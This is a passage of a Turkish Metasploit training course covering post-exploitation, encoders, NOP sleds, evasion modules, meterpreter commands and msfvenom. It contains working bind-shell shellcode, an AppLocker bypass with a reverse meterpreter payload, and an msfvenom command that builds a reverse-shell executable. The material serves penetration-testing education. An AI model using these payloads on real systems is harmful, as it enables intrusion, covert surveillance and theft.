+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 payload(linux/x64/shell_bind_tcp) &gt; generate -f python LHOST=<span class="tok-num">127.0.0.1</span>
+<span class="tok-prompt"># </span>linux/x64/shell_bind_tcp - <span class="tok-num">86</span> bytes
+<span class="tok-prompt"># </span><span class="tok-url">https://metasploit.com/</span>
+<span class="tok-prompt"># </span>VERBOSE=false, LPORT=<span class="tok-num">4444</span>, RHOST=, PrependFork=false, 
+<span class="tok-prompt"># </span>PrependSetresuid=false, PrependSetreuid=false, 
+<span class="tok-prompt"># </span>PrependSetuid=false, PrependSetresgid=false, 
+<span class="tok-prompt"># </span>PrependSetregid=false, PrependSetgid=false, 
+<span class="tok-prompt"># </span>PrependChrootBreak=false, AppendExit=false, 
+<span class="tok-prompt"># </span>AutoVerifySession=true
+buf =  b""
+buf += b"\x6a\x29\x58\x99\x6a\x02\x5f\x6a\x01\x5e\x0f\x05"
+buf += b"\x48\x97\x52\xc7\x04\x24\x02\x00\x11\x5c\x48\x89"
+buf += b"\xe6\x6a\x10\x5a\x6a\x31\x58\x0f\x05\x6a\x32\x58"
+buf += b"\x0f\x05\x48\x31\xf6\x6a\x2b\x58\x0f\x05\x48\x97"
+buf += b"\x6a\x03\x5e\x48\xff\xce\x6a\x21\x58\x0f\x05\x75"
+buf += b"\xf6\x6a\x3b\x58\x99\x48\xbb\x2f\x62\x69\x6e\x2f"
+buf += b"\x73\x68\x00\x53\x48\x89\xe7\x52\x57\x48\x89\xe6"
+buf += b"\x0f\x05"</code></pre></div></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 6 / 11</div><h1>Exploit Sonrası</h1></header><div class="training-markdown"><p>Post exploitation modülleri, bir makine ele geçirildikten ve bir meterpreter oturumu açıldıktan sonra kullanılır. Bir makineden veri toplama, yetki yükseltme gibi çeşitli görevleri yerine getirirler.</p>
+<p>Bir sisteme sızdıktan sonra, hedefin iç ağlarına daha fazla erişim kazanmak için yönlendirme (pivoting) yapmak ve sistemler arası ilerlerken izlerimizi temizlemek isteyebiliriz. Bir sızma testi uzmanı, diğer potansiyel hedefler için paketleri dinlemeyi, daha fazla bilgi veya erişim elde etmek için dkayıt defterlerini düzenlemeyi veya daha kalıcı sistem erişimi sağlamak için bir backdoor yerleştirmek isteyebilir.</p>
+<p><strong>Not:</strong> Post exploitation modülleri hali hazırda açılmış bir Metasploit oturumu gerektirir.</p>
+<h2 id="baslik-1" tabindex="-1">Bilgi Toplama</h2>
+<p>Bilgi toplama ile ilgili post exploitation modüllerini aramak için <code>search type:post gather</code> şeklinde arama yapabiliriz.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Bilgi Toplama: büyüt"><img decoding="async" class="loading-image is-shown" alt="Bilgi Toplama" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image21-c9fa32ba2.webp"></button></span></p>
+<h3 id="baslik-2" tabindex="-1">Uygulama</h3>
+<p>Öncelikle bir hedefe sızarak meterpreter oturumu almamız gerekiyor. Bu uygulamada ilk meterpreter oturumunun alınmasından sonrası anlatılacaktır.</p>
+<p><strong>1.</strong> Meterpreter oturumumuzu <code>CTRL+Z</code> tuş kombinasyonunu kullanarak arka plana atalım. Ardından <code>sessions</code> komutunu çalıştırdığımızda aktif oturumların listesini görebiliriz.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Uygulama: büyüt"><img decoding="async" class="loading-image is-shown" alt="Uygulama" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-285f0d602.webp"></button></span></p>
+<p><strong>2.</strong> Şimdi bir post-exploitation modülünü seçelim. Sistem hakkında bilgi toplamak için <code>post/linux/gather/enum_system</code> modülünü seçebiliriz. <code>use</code> komutu ile bu modülü seçelim.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Uygulama: büyüt"><img decoding="async" class="loading-image is-shown" alt="Uygulama" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-2-447154621.webp"></button></span></p>
+<p><strong>3.</strong> Seçtiğimiz modülün <code>options</code> komutu ile konfigürasyonlarına baktığımızda <strong>SESSION</strong> değerini ayarlamamız gerektiğini görüyoruz. Bu SESSION değerine aktif olan meterpreter oturumumuzun id sini atamamız gerekiyor. Bunun için <code>sessions</code> komutunu kullanarak aktif oturumumuzun id sini öğrenip gerekli konfigürasyonu yapalım.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Uygulama: büyüt"><img decoding="async" class="loading-image is-loading" alt="Uygulama" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-3-a7a9e9044.webp"></button></span></p>
+<p><strong>4.</strong> Şimdi <code>run</code> komutu ile post exploitation modülünü çalıştıralım.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Uygulama: büyüt"><img decoding="async" class="loading-image is-loading" alt="Uygulama" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-4-ffcd07846.webp"></button></span></p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 7 / 11</div><h1>Kodlayıcılar</h1></header><div class="training-markdown"><p>Encoders, bir payload'ın ham verisini alır ve belirli bir kodlama algoritması kullanarak yeniden düzenler. Bu işlem, genellikle "kötü karakterler" olarak adlandırılan, hedef sistemde sorunlara neden olabilecek veya payload'ın düzgün çalışmasını engelleyebilecek karakterleri maskeler.</p>
+<p>Örneğin, birçok sistemde null byte (\x00) gibi karakterler, bir stringin sonunu işaret eder. Eğer bir payload içerisinde bu tür karakterler bulunursa, sistem payload'ı doğru şekilde işleyemeyebilir. Kodlayıcılar, bu tür sorunlardan kaçınmamıza yardımcı olur.</p>
+<h2 id="baslik-1" tabindex="-1">Neden Kodlayıcılar Kullanılır?</h2>
+<ul>
+<li><strong>Kötü Karakterleri Maskeler:</strong> Kötü karakterler, payload'ın hedef sistemde beklenildiği gibi çalışmamasına neden olabilir. Kodlayıcılar, bu karakterleri maskeleyerek payload'ın sorunsuz çalışmasını sağlar.</li>
+<li><strong>Güvenlik Ürünlerini Atlatma:</strong> Antivirüs yazılımları ve diğer güvenlik ürünleri, bilinen zararlı yazılım imzalarını arar. Kodlayıcılar, payload'ın bu tür güvenlik önlemleri tarafından tespit edilmesini zorlaştırarak, saldırının başarılı olma şansını artırır.</li>
+<li><strong>Esneklik Sağlar:</strong> Farklı kodlayıcılar, çeşitli durumlar ve hedef sistemler için özelleştirilebilir. Bu, saldırganın ihtiyaçlarına göre en uygun kodlama yöntemini seçebilmesini sağlar.</li>
+</ul>
+<h2 id="baslik-2" tabindex="-1">Kodlayıcılar Nasıl Kullanılır?</h2>
+<p>MSFConsole'da kodlayıcıları listelemek için aşağıdaki komut kullanılabilir.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 &gt; show encoders</code></pre></div>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Kodlayıcılar Nasıl Kullanılır?: büyüt"><img decoding="async" class="loading-image is-shown" alt="Kodlayıcılar Nasıl Kullanılır?" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-1-eaa76e21f.webp"></button></span></p>
+<p>Bu komut, Metasploit'in sunduğu çeşitli kodlayıcıları ve her birinin ne için kullanıldığını listeler. Daha sonra, bir exploit veya payload ile birlikte kullanılmak üzere uygun bir kodlayıcı seçebilirsiniz.</p>
+<p>Örneğin, bir payload için belirli bir kodlayıcı kullanmak istiyorsanız, şu adımları takip edebilirsiniz:</p>
+<ol>
+<li>Payload'ınızı seçin.</li>
+<li><code>set encoder &lt;encoder_name&gt;</code> komutu ile kodlayıcıyı ayarlayın.</li>
+<li><code>generate</code> komutu ile payloadı oluşturun.</li>
+<li>Payload'ı hedefte çalıştırın.</li>
+</ol>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Kodlayıcılar Nasıl Kullanılır?: büyüt"><img decoding="async" class="loading-image is-shown" alt="Kodlayıcılar Nasıl Kullanılır?" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-5-15afa2461.webp"></button></span></p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 8 / 11</div><h1>Nops</h1></header><div class="training-markdown"><p>"Nop", "No Operation" ifadesinin kısaltmasıdır. Adından da anlaşılacağı üzere, bu komutlar herhangi bir işlem yapmazlar. Nops genellikle bir işlemciye herhangi bir işlem yapmadan sonraki komuta geçmesi talimatı verir.</p>
+<p>Nops modülleri, exploitler sırasında "NOP sled" veya "NOP slide" olarak bilinen teknikleri uygulamak için kullanılır. Bu teknik, exploitin başarılı bir şekilde çalışmasını sağlamak için önemli bir role sahiptir.</p>
+<h2 id="baslik-1" tabindex="-1">Nops'un Kullanım Amacı</h2>
+<p>Nops'un başlıca kullanım amacı, hedef sistemin belleğindeki belirli bir konuma güvenilir bir şekilde "kayma" sağlamaktır. Bir exploit, hedef sistemin belleğinde bir kod parçasını çalıştırmayı amaçlar. Ancak, bu kodun bellekte tam olarak nereye yerleşeceğini önceden bilmek her zaman mümkün olmayabilir. Nops sledi, bu belirsizliği yönetmenin bir yoludur.</p>
+<p>Bir Nops sledi, zararlı kodun önüne yerleştirilen bir dizi "nop" komutundan oluşur. Saldırgan, exploitin nerede başlayacağını tam olarak bilemese bile, exploit koduna herhangi bir bellek adresinden "kayarak" ulaşabilir.</p>
+<h2 id="baslik-2" tabindex="-1">Nops'un Kullanımı</h2>
+<p>Metasploit'te Nops kullanımı genellikle otomatiktir ve MSFConsole, bir exploit oluşturulurken uygun noktalara Nops ekler. Ancak, kullanıcılar msfconsole üzerinden Nops modüllerini manuel olarak da yönetebilirler.</p>
+<p>Nops modüllerini listelemek için aşağıdaki komut kullanılır.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 &gt; show nops</code></pre></div>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Nops'un Kullanımı: büyüt"><img decoding="async" class="loading-image is-shown" alt="Nops'un Kullanımı" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-6-544a3039b.webp"></button></span></p>
+<p>Bu komut, kullanılabilir Nops modüllerini listeler. Bir exploit oluştururken veya bir payload hazırlarken, bu Nops modüllerinden birini seçerek exploitin/payloadın daha esnek ve güvenilir hale gelmesini sağlayabilirsiniz.</p>
+<p>Örneğin, bir payload için belirli bir Nops modülü kullanmak istiyorsanız, şu adımları izleyebilirsiniz:</p>
+<ol>
+<li>Payload'ınızı seçin.</li>
+<li><code>set NOP &lt;nop_module&gt;</code> komutu ile Nops modülünü ayarlayın.</li>
+<li><code>generate</code> komutu ile payloadı oluşturun.</li>
+<li>Payload'ı hedefte çalıştırın.</li>
+</ol>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Nops'un Kullanımı: büyüt"><img decoding="async" class="loading-image is-shown" alt="Nops'un Kullanımı" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-7-18230feff.webp"></button></span></p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 9 / 11</div><h1>Evasion</h1></header><div class="training-markdown"><p>Evasion modülleri, hedef sistemlerdeki güvenlik önlemleri (antivirüs yazılımları, IDS/IPS sistemleri vb.) tarafından tespit edilmeden exploit ve payloadların başarılı bir şekilde yürütülmesini sağlayan stratejileri uygular. Bu modüller, saldırıların fark edilmesini zorlaştıran çeşitli teknikler içerir.</p>
+<h2 id="baslik-1" tabindex="-1">Evasion Modüllerinin Kullanım Amacı</h2>
+<p>Evasion modülleri, exploitlerin hazırlanması ve çalıştırılması aşamasında kullanılır. Bir saldırgan, güvenlik önlemlerini atlatmak ve hedef sistemlere mümkün olan en az dikkati çekerek erişmek için bu modülleri kullanır.</p>
+<h2 id="baslik-2" tabindex="-1">Evasion Modüllerinin Kullanımı</h2>
+<p>Metasploit'te mevcut evasion modüllerini görmek için msfconsole'da şu komutu kullanabilirsiniz:</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 &gt; show evasion</code></pre></div>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Evasion Modüllerinin Kullanımı: büyüt"><img decoding="async" class="loading-image is-shown" alt="Evasion Modüllerinin Kullanımı" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-8-bc4653ffa.webp"></button></span></p>
+<p>Bu komut, kullanılabilir tüm evasion modüllerini listeler ve her birinin ne için kullanıldığına dair kısa bir açıklama sağlar.</p>
+<p>Örneğin, Windows ortamlarında AppLocker gibi politika tabanlı uygulama kontrol sistemlerini veya antivirüs yazılımlarını atlatmak için aşağıdaki adımlar izlenebilir.</p>
+<ol>
+<li>Evasion modülünün seçilmesi.</li>
+</ol>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 &gt; use evasion/windows/applocker_evasion_msbuild
+msf6 evasion(windows/applocker_evasion_msbuild) &gt; </code></pre></div>
+<ol start="2">
+<li>Payloadın seçilmesi.</li>
+</ol>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 evasion(windows/applocker_evasion_msbuild) &gt; set PAYLOAD windows/x64/meterpreter_reverse_tcp
+PAYLOAD =&gt; windows/x64/meterpreter_reverse_tcp</code></pre></div>
+<ol start="3">
+<li>Gerekli ayarların yapılması.</li>
+</ol>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 evasion(windows/applocker_evasion_msbuild) &gt; set LHOST <span class="tok-num">172.20.5.144</span>
+LHOST =&gt; <span class="tok-num">172.20.5.144</span>
+msf6 evasion(windows/applocker_evasion_msbuild) &gt; set LPORT <span class="tok-num">4444</span>
+LPORT =&gt; <span class="tok-num">4444</span></code></pre></div>
+<ol start="4">
+<li>Evasion modülünün çalıştırılması</li>
+</ol>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 evasion(windows/applocker_evasion_msbuild) &gt; run
+
+[+] msbuild.txt stored at /root/.msf4/local/msbuild.txt
+[*] Copy msbuild.txt to the target
+[*] Execute using: C:\Windows\Microsoft.Net\Framework64\[.NET Version]\MSBuild.exe msbuild.txt</code></pre></div>
+<p>Bu evasion modülü, MSBuild aracılığıyla AppLocker politikalarını atlayarak kötü amaçlı kodun çalıştırılmasını sağlayan bir payload oluşturur ve gönderir. Eğer hedef sistemde AppLocker politikaları aktifse ve MSBuild güvenilen bir uygulama olarak listelenmişse, bu teknik yüksek bir başarı şansına sahiptir.</p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 10 / 11</div><h1>Meterpreter</h1></header><div class="training-markdown"><p>Meterpreter, hedef sistem üzerinde gelişmiş etkileşim sağlayan, RAM'de çalışan bir payload türüdür. Standart shell erişiminden çok daha fazlasını sunar; dosya sistemi manipülasyonu, sistemde bilgi toplama ve ağ etkileşimleri gibi işlemleri gerçekleştirebilir. Meterpreter, tamamen bellekte çalıştığı için disk üzerinde iz bırakmaz ve bu da güvenlik araçları tarafından yakalanmasını zorlaştırır.</p>
+<p>Meterpreter, bellek içi DLL enjeksiyon stager'larını kullanan ve çalışma zamanında ağ üzerinden genişletilebilen gelişmiş, dinamik olarak genişletilebilir bir payload'dır. Stager soketi üzerinden iletişim kurar ve kapsamlı bir istemci tarafı Ruby API'si sunar.</p>
+<h2 id="baslik-1" tabindex="-1">Meterpreter Nasıl Çalışır?</h2>
+<ul>
+<li>Hedef, ilk olarak stager'ı çalıştırır. Bu genellikle bind, reverse, findtag, passivex vb. olur.</li>
+<li>Stager, DLL'i yükler. Reflective stub, DLL'in yüklenmesini/enjekte edilmesini yönetir.</li>
+<li>Meterpreter çekirdeği başlatılır, soket üzerinden bir TLS/1.0 bağlantısı kurar ve bir GET gönderir. Metasploit, bu GET'i alır ve istemciyi yapılandırır.</li>
+<li>Son olarak, Meterpreter extension'ları yükler. Genellikle stdapi'yi yükler ve modül yönetici hakları veriyorsa priv'i de yükler. Tüm bu uzantılar, bir TLV protokolü kullanılarak TLS/1.0 üzerinden yüklenir.</li>
+</ul>
+<h2 id="baslik-2" tabindex="-1">Meterpreter Tasarım Hedefleri</h2>
+<h3 id="baslik-3" tabindex="-1">Gizlilik</h3>
+<ul>
+<li>Meterpreter tamamen bellekte bulunur ve diske hiçbir şey yazmaz.</li>
+<li>Yeni süreçler oluşturulmaz; Meterpreter, tehlikeye atılan sürece enjekte edilir ve diğer çalışan süreçlere kolayca geçiş yapabilir.</li>
+<li>Varsayılan olarak, Meterpreter şifreli iletişim kullanır.</li>
+<li>Bunların tümü, hedef makinede çok sınırlı iz bırakır.</li>
+</ul>
+<h3 id="baslik-4" tabindex="-1">Güçlü</h3>
+<ul>
+<li>Meterpreter, kanallaştırılmış bir iletişim sistemini kullanır.</li>
+<li>TLV protokolünün çok az sınırlaması vardır.</li>
+</ul>
+<h3 id="baslik-5" tabindex="-1">Genişletilebilir</h3>
+<ul>
+<li>Özellikler çalışma zamanında artırılabilir ve ağ üzerinden yüklenir.</li>
+<li>Meterpreter'a yeni özellikler eklemek basittir.</li>
+</ul>
+<h2 id="baslik-6" tabindex="-1">Meterpreter Komutları</h2>
+<p>Meterpreter oturumu açmayı başardığımızda hedef sistem üzerinde çalıştırabileceğimiz gelişmiş komutlar otomatik olarak yüklenir ve kullanımımıza sunulur. Meterpreter oturumunda çalıştırabileceğimiz komutlar yüklediğimiz sisteme göre(Android, Windows, Linux vb.) değişiklik gösterebilir.</p>
+<p><strong>NOT: Aşağıda bulunan komutlar listesi, Linux sistemde açılan bir meterpreter oturumunda çalıştırılabilir komutları barındırır. Android gibi farklı işletim sistemlerinde apk dosyası yükleme ya da çalıştırma gibi farklı komutlar da bulunur.</strong></p>
+<h3 id="baslik-7" tabindex="-1">help</h3>
+<p>Çalıştırabileceğimiz komutların listesini almak için <code>help</code> komutunu çalıştırabiliriz.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="help: büyüt"><img decoding="async" class="loading-image is-shown" alt="help" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-9-7f2438e36.webp"></button></span></p>
+<h3 id="baslik-8" tabindex="-1">Temel Komutlar</h3>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>Command                   Description
+-------                   -----------
+?                         Help menu
+background                Backgrounds the current session
+bg                        Alias for background
+bgkill                    Kills a background meterpreter script
+bglist                    Lists running background scripts
+bgrun                     Executes a meterpreter script as a background thread
+channel                   Displays information or control active channels
+close                     Closes a channel
+detach                    Detach the meterpreter session (for http/https)
+disable_unicode_encoding  Disables encoding of unicode strings
+enable_unicode_encoding   Enables encoding of unicode strings
+exit                      Terminate the meterpreter session
+guid                      Get the session GUID
+help                      Help menu
+info                      Displays information about a Post module
+irb                       Open an interactive Ruby shell on the current session
+load                      Load one or more meterpreter extensions
+machine_id                Get the MSF ID of the machine attached to the session
+pry                       Open the Pry debugger on the current session
+quit                      Terminate the meterpreter session
+read                      Reads data from a channel
+resource                  Run the commands stored in a file
+run                       Executes a meterpreter script or Post module
+secure                    (Re)Negotiate TLV packet encryption on the session
+sessions                  Quickly switch to another session
+use                       Deprecated alias for "load"
+uuid                      Get the UUID for the current session
+write                     Writes data to a channel</code></pre></div>
+<h3 id="baslik-9" tabindex="-1">Dosya Sistemi Komutları</h3>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>Command                   Description
+-------                   -----------
+cat                       Read the contents of a file to the screen
+cd                        Change directory
+checksum                  Retrieve the checksum of a file
+chmod                     Change the permissions of a file
+cp                        Copy source to destination
+del                       Delete the specified file
+dir                       List files (alias for ls)
+download                  Download a file or directory
+edit                      Edit a file
+getlwd                    Print local working directory
+getwd                     Print working directory
+lcat                      Read the contents of a local file to the screen
+lcd                       Change local working directory
+lls                       List local files
+lmkdir                    Create new directory on local machine
+lpwd                      Print local working directory
+ls                        List files
+mkdir                     Make directory
+mv                        Move source to destination
+pwd                       Print working directory
+rm                        Delete the specified file
+rmdir                     Remove directory
+search                    Search for files
+upload                    Upload a file or directory</code></pre></div>
+<h3 id="baslik-10" tabindex="-1">Ağ Komutları</h3>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>Command                   Description
+-------                   -----------
+arp                       Display the host ARP cache
+getproxy                  Display the current proxy configuration
+ifconfig                  Display interfaces
+ipconfig                  Display interfaces
+netstat                   Display the network connections
+portfwd                   Forward a local port to a remote service
+resolve                   Resolve a set of host names on the target
+route                     View and modify the routing table</code></pre></div>
+<h3 id="baslik-11" tabindex="-1">Sistem Komutları</h3>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>Command                   Description
+-------                   -----------
+execute                   Execute a command
+getenv                    Get one or more environment variable values
+getpid                    Get the current process identifier
+getuid                    Get the user that the server is running as
+kill                      Terminate a process
+localtime                 Displays the target system local date and time
+pgrep                     Filter processes by name
+pkill                     Terminate processes by name
+ps                        List running processes
+shell                     Drop into a system command shell
+suspend                   Suspends or resumes a list of processes
+sysinfo                   Gets information about the remote system, such as OS</code></pre></div>
+<h3 id="baslik-12" tabindex="-1">Webcam Komutları</h3>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>Command                   Description
+-------                   -----------
+webcam_chat               Start a video chat
+webcam_list               List webcams
+webcam_snap               Take a snapshot from the specified webcam
+webcam_stream             Play a video stream from the specified webcam</code></pre></div>
+<h3 id="baslik-13" tabindex="-1">Mikrofon Komutları</h3>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>Command                   Description
+-------                   -----------
+listen                    listen to a saved audio recording via audio player
+mic_list                  list all microphone interfaces
+mic_start                 start capturing an audio stream from the target mic
+mic_stop                  stop capturing audio</code></pre></div>
+<h3 id="baslik-14" tabindex="-1">Ses Çıkış Komutları</h3>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>Command                   Description
+-------                   -----------
+play                      play a waveform audio file (.wav) on the target system</code></pre></div></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 11 / 11</div><h1>MSFVenom</h1></header><div class="training-markdown"><p>MSFvenom, Msfpayload ve Msfencode araçlarının tek bir Metasploit Framework uygulamasında birleştirildiği halidir. 8 Haziran 2015 itibarıyla MSFvenom, MSFpayload ve MSFencode'un yerini almıştır.</p>
+<p>MSFvenom'un avantajları:</p>
+<ul>
+<li>Tek bir araç</li>
+<li>Standartlaştırılmış komut satırı seçenekleri</li>
+<li>Artırılmış hız</li>
+</ul>
+<p>MSFvenom ile birlikte bir çok farklı platforma yönelik payloadlar üretebiliriz. Örneğin Windows işletim sistemlerine yönelik backdoor bırakmak için bir exe dosyası, Linux işletim sistemlerine yönelik bir elf dosyası ya da Android işletim sistemlerine yönelik apk dosyaları vb.</p>
+<p>Aşağıdaki görselde MSFvenom ile birlikte payload üretebileceğimiz platformların listesi yer almaktadır.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Ders görseli: büyüt"><img decoding="async" class="loading-image is-shown" alt="Ders görseli" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-10-6d397a397.webp"></button></span></p>
+<p>MSFvenom, zararlı yazılımların hızlı bir şekilde oluşturulmasına ve mevcut güvenlik çözümlerini atlatmak için payload'ların kodlanmasına (encode) olanak tanır. MSFvenom esneklik ve güçlü entegrasyon imkanları sunar. Exploitler, payloadlar, encoderlar ve Meterpreter gibi önceki konularda ele aldığımız araçlarla birlikte MSFvenom, bir siber güvenlik uzmanının araç kutusundaki temel elemanlardan biridir.</p>
+<h2 id="baslik-1" tabindex="-1">MSFvenom Kullanımı</h2>
+<p>MSFvenom ile zararlı bir uygulama üretmek için temel kullanım aşağıdaki gibidir.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msfvenom <span class="tok-flag">-p</span> &lt;payload&gt; LHOST=&lt;listen-ip&gt; LPORT=&lt;listen-port&gt; <span class="tok-flag">-f</span> &lt;format&gt; <span class="tok-flag">-o</span> &lt;outputfile&gt;</code></pre></div>
+<p>Örnek:</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msfvenom <span class="tok-flag">-p</span> windows/meterpreter/reverse_tcp LHOST=<span class="tok-num">172.20.5.187</span> LPORT=<span class="tok-num">1337</span> <span class="tok-flag">-f</span> exe <span class="tok-flag">-o</span> meterpreter_shell.exe</code></pre></div>
+<p>Bu komut, Windows işletim sistemi için reverse shell bağlantısı kuran meterpreter payload'ı içeren bir .exe dosyası oluşturur. Oluşturulan meterpreter_shell.exe hedef sistemde çalıştırıldığında belirlenen LHOST ve LPORT adresine bağlanır ve bir reverse shell sağlar.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="MSFvenom Kullanımı: büyüt"><img decoding="async" class="loading-image is-shown" alt="MSFvenom Kullanımı" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image-11-c13c55844.webp"></button></span></p></div>
+</article>
+
+    <script src="../assets/app.js"></script>
+</body>
+</html>
